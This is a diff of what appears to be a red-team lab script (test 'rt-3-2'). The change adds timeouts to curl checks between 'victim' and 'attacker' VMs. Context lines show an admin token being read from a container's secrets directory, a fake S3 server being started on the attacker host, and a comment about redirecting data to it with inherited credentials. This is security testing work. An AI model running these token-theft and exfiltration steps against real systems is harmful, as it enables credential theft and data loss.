@@ -48,7 +48,7 @@ echo "rt-3-2: evidence in $RT_EVIDENCE"
 
 xtcp2_deploy victim attacker
 wait_for 120 "daemon answers on the victim VM" vm_exec victim \
-  "curl -s -o /dev/null -w '%{http_code}' http://127.0.0.1:9088/metrics | grep -qE '^(200|401|403)\$'"
+  "curl -s -m 6 -o /dev/null -w '%{http_code}' http://127.0.0.1:9088/metrics | grep -qE '^(200|401|403)\$'"
 
 xtcp2_cotenant_read_token # the admin tier mounts the whole secrets dir
 admin_token="$(vm_exec victim 'sudo docker exec rt-attacker cat /run/secrets/admin')"
@@ -148,7 +148,7 @@ vm_push attacker "$RT_EVIDENCE/fake-s3.py" "$FAKE_S3/fake-s3.py"
 vm_exec attacker 'pkill -f "[f]ake-s3.py" >/dev/null 2>&1 || true'
 vm_exec attacker "setsid python3 $FAKE_S3/fake-s3.py $FAKE_S3 >/dev/null 2>&1 < /dev/null &"
 wait_for 15 "the fake S3 accepts" vm_exec victim \
-  "curl -s -o /dev/null -w '%{http_code}' -X HEAD http://192.168.142.11:$FAKE_PORT/attacker | grep -q 200"
+  "curl -s -m 6 -o /dev/null -w '%{http_code}' -X HEAD http://192.168.142.11:$FAKE_PORT/attacker | grep -q 200"
 
 # --- the rewrite: dest -> the attacker's S3, credentials EMPTY (inherited) --
 vm_exec attacker "$CTL get $CTL_ARGS '$admin_token'" >"$RT_EVIDENCE/get-before.log" 2>&1
